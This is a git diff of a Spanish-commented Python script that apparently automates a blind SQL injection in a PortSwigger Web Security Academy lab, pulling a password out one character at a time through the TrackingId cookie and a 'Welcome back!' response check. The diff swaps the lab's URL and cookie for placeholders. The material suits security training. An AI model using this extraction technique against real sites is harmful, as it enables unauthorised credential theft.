@@ -17,8 +17,8 @@ def def_handler(sig, frame):
 signal.signal(signal.SIGINT, def_handler)
 
 # Variables globales (actualiza la URL y la cookie TrackingId de tu laboratorio)
-url = 'https://0aa6001703fbe87e806cd061009e0082.web-security-academy.net/'
-tracking_id = 'QsJjPjPfvOjChOiN'
+url = 'URL'
+tracking_id = 'TRAKING_ID'
 characters = string.ascii_lowercase + string.digits
 
 def makeSQLi():
@@ -45,7 +45,7 @@ def makeSQLi():
                 log.failure(f"Error de conexión: {e}")
                 sys.exit(1)
 
-            if "Welcome back!" in r.text:
+            if "Welcome back!" in r.text: #mensaje depende que cambia de la pagina
                 password += char
                 p2.status(password)
                 found_char = True
